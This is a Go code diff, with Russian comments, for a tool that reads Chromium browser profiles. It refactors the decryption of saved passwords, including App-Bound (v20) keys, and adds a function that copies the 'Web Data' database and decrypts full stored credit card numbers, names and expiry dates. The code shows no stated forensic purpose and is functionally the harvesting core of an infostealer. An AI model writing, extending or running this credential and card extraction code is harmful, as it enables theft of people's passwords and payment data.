@@ -7,6 +7,7 @@ import (
 	"encoding/base64"
 	"encoding/json"
 	"errors"
+	"fmt"
 	"net/url"
 	"os"
 	"path/filepath"
@@ -148,6 +149,67 @@ func chromeTime(v int64) int64 {
 	return sec
 }
 
+// chromiumKeyring — ключи расшифровки профиля Chromium (v10 DPAPI и v20 App-Bound).
+type chromiumKeyring struct {
+	aesKey          []byte
+	keyErr          error
+	appBoundPayload []byte
+	appBoundErr     error
+	v20Key          []byte
+	v20KeyErr       error
+	v20Tried        bool
+}
+
+func loadChromiumKeyring(userDataRoot, browserName string) *chromiumKeyring {
+	k := &chromiumKeyring{}
+	k.aesKey, k.keyErr = chromiumKey(userDataRoot)
+	state, stateErr := readLocalState(userDataRoot)
+	if stateErr != nil {
+		k.appBoundErr = stateErr
+	} else if state.AppBoundEncryptedKey == "" {
+		k.appBoundErr = errors.New("os_crypt.app_bound_encrypted_key отсутствует")
+	} else {
+		k.appBoundPayload, k.appBoundErr = parseAppBoundEncryptedKey(state.AppBoundEncryptedKey)
+	}
+	_ = browserName
+	return k
+}
+
+func (k *chromiumKeyring) ensureV20(browserName string) ([]byte, error) {
+	if !k.v20Tried {
+		k.v20Tried = true
+		if k.appBoundErr == nil {
+			k.v20Key, k.v20KeyErr = decryptAppBoundKey(k.appBoundPayload, browserName)
+		} else {
+			k.v20KeyErr = k.appBoundErr
+		}
+	}
+	return k.v20Key, k.v20KeyErr
+}
+
+// decrypt расшифровывает blob Chromium (v10/v11 — AES-GCM/DPAPI-ключ, v20 — App-Bound).
+func (k *chromiumKeyring) decrypt(blob []byte, browserName string) (value string, status string, err error) {
+	if len(blob) == 0 {
+		return "", "skipped_empty", nil
+	}
+	if bytes.HasPrefix(blob, []byte("v20")) {
+		key, kerr := k.ensureV20(browserName)
+		if kerr != nil {
+			return "", "skipped_app_bound", kerr
+		}
+		v, derr := decryptChromiumV20(blob, key)
+		if derr != nil {
+			return "", "failed", derr
+		}
+		return v, "decrypted", nil
+	}
+	v, st, derr := decryptChromiumPassword(blob, k.aesKey)
+	if derr != nil && k.keyErr != nil && st == "failed" {
+		derr = fmt.Errorf("%v: %w", k.keyErr, derr)
+	}
+	return v, st, derr
+}
+
 // readChromiumProfile извлекает логины из shadow-копии Login Data.
 func readChromiumProfile(dbPath, profileName, browserName string) ([]LoginRecord, []string) {
 	var records []LoginRecord
@@ -163,31 +225,7 @@ func readChromiumProfile(dbPath, profileName, browserName string) ([]LoginRecord
 
 	// Ключи читаем из Local State рядом с профилем (v10 — DPAPI, v20 — App-Bound).
 	userDataRoot := chromiumUserDataRoot(filepath.Dir(dbPath))
-	aesKey, keyErr := chromiumKey(userDataRoot)
-	state, stateErr := readLocalState(userDataRoot)
-	var appBoundPayload []byte
-	var appBoundErr error
-	if stateErr != nil {
-		appBoundErr = stateErr
-	} else if state.AppBoundEncryptedKey == "" {
-		appBoundErr = errors.New("os_crypt.app_bound_encrypted_key отсутствует")
-	} else {
-		appBoundPayload, appBoundErr = parseAppBoundEncryptedKey(state.AppBoundEncryptedKey)
-	}
-	var v20Key []byte
-	var v20KeyErr error
-	v20Tried := false
-	ensureV20 := func() ([]byte, error) {
-		if !v20Tried {
-			v20Tried = true
-			if appBoundErr == nil {
-				v20Key, v20KeyErr = decryptAppBoundKey(appBoundPayload, browserName)
-			} else {
-				v20KeyErr = appBoundErr
-			}
-		}
-		return v20Key, v20KeyErr
-	}
+	ring := loadChromiumKeyring(userDataRoot, browserName)
 
 	db, err := openSQLite(shadow)
 	if err != nil {
@@ -222,34 +260,15 @@ func readChromiumProfile(dbPath, profileName, browserName string) ([]LoginRecord
 			LastUsedUnix: chromeTime(lastUsed),
 			CreatedUnix:  chromeTime(created),
 		}
-		if len(blob) == 0 {
-			rec.DecryptStatus = "skipped_empty"
-		} else if bytes.HasPrefix(blob, []byte("v20")) {
-			key, kerr := ensureV20()
-			if kerr != nil {
-				rec.DecryptStatus = "skipped_app_bound"
-				rec.Error = kerr.Error()
-			} else if pw, derr := decryptChromiumV20(blob, key); derr != nil {
-				rec.DecryptStatus = "failed"
-				rec.Error = derr.Error()
-			} else {
-				rec.DecryptStatus = "decrypted"
-				rec.Password = pw
-			}
+		pw, status, derr := ring.decrypt(blob, browserName)
+		rec.DecryptStatus = status
+		if derr != nil {
+			rec.Error = derr.Error()
 		} else {
-			pw, status, derr := decryptChromiumPassword(blob, aesKey)
-			rec.DecryptStatus = status
-			if derr != nil {
-				rec.Error = derr.Error()
-				if keyErr != nil && status == "failed" {
-					rec.Error = keyErr.Error() + ": " + derr.Error()
-				}
-			} else {
-				rec.Password = pw
-			}
-			if decErr != nil {
-				rec.Error = decErr.Error()
-			}
+			rec.Password = pw
+		}
+		if decErr != nil {
+			rec.Error = decErr.Error()
 		}
 		records = append(records, rec)
 	}
@@ -257,6 +276,81 @@ func readChromiumProfile(dbPath, profileName, browserName string) ([]LoginRecord
 		errs = append(errs, "rows: "+err.Error())
 	}
 	return records, errs
+}
+
+// readChromiumCards извлекает банковские карты из shadow-копии Web Data (таблица credit_cards).
+func readChromiumCards(profileDir, profileName, browserName string) ([]CardRecord, []string) {
+	var cards []CardRecord
+	var errs []string
+	dbPath := filepath.Join(profileDir, "Web Data")
+	if !fileExists(dbPath) {
+		return cards, errs
+	}
+	shadow, cleanup, err := shadowCopy(dbPath)
+	if err != nil {
+		return cards, append(errs, "shadow copy Web Data: "+err.Error())
+	}
+	defer cleanup()
+
+	userDataRoot := chromiumUserDataRoot(profileDir)
+	ring := loadChromiumKeyring(userDataRoot, browserName)
+	db, err := openSQLite(shadow)
+	if err != nil {
+		return cards, append(errs, "sqlite Web Data: "+err.Error())
+	}
+	defer db.Close()
+
+	var tableCount int
+	if err := db.QueryRow(`SELECT COUNT(*) FROM sqlite_master WHERE type='table' AND name='credit_cards'`).Scan(&tableCount); err != nil {
+		return cards, append(errs, "sqlite_master: "+err.Error())
+	}
+	if tableCount == 0 {
+		return cards, errs
+	}
+
+	rows, err := db.Query(`SELECT COALESCE(name_on_card,''), COALESCE(expiration_month,0), COALESCE(expiration_year,0), COALESCE(length(card_number_encrypted),0), COALESCE(hex(card_number_encrypted),'') FROM credit_cards`)
+	if err != nil {
+		return cards, append(errs, "query credit_cards: "+err.Error())
+	}
+	defer rows.Close()
+	for rows.Next() {
+		var name, numHex string
+		var expMonth, expYear, numLen int
+		if err := rows.Scan(&name, &expMonth, &expYear, &numLen, &numHex); err != nil {
+			errs = append(errs, "scan credit_cards: "+err.Error())
+			continue
+		}
+		blob, decErr := hexDecode(numHex)
+		card := CardRecord{
+			Browser: browserName,
+			Profile: profileName,
+			Name:    name,
+		}
+		if expMonth >= 1 && expMonth <= 12 {
+			card.ExpMonth = fmt.Sprintf("%02d", expMonth)
+		}
+		if expYear >= 1970 && expYear <= 2200 {
+			card.ExpYear = fmt.Sprintf("%04d", expYear)
+		}
+		number, status, derr := ring.decrypt(blob, browserName)
+		card.DecryptStatus = status
+		if derr != nil {
+			card.Error = derr.Error()
+		} else if status == "decrypted" {
+			card.Number = number
+			if len(number) >= 4 {
+				card.Last4 = number[len(number)-4:]
+			}
+		}
+		if decErr != nil {
+			card.Error = decErr.Error()
+		}
+		cards = append(cards, card)
+	}
+	if err := rows.Err(); err != nil {
+		errs = append(errs, "rows credit_cards: "+err.Error())
+	}
+	return cards, errs
 }
 
 func hexDecode(s string) ([]byte, error) {
